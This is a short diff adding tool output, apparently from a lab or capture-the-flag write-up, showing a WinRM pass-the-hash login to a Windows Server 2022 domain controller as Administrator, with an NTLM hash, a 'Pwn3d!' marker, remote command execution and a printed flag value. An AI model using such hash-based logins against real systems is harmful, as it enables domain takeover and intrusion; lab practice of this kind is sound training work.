@@ -1,0 +1,4 @@
+WINRM                    10.0.21.178     5985   DC01             [*] Windows Server 2022 Build 20348 (name:DC01) (domain:hacksmarter.local) 
+WINRM                    10.0.21.178     5985   DC01             [+] hacksmarter.local\Administrator:4366ec0f86e29be2a4a5e87a1ba922ec (Pwn3d!)
+WINRM                    10.0.21.178     5985   DC01             [+] Executed command (shell type: cmd)
+WINRM                    10.0.21.178     5985   DC01             fcf1dd0f08d1068a2f151fd2ec5ecf05
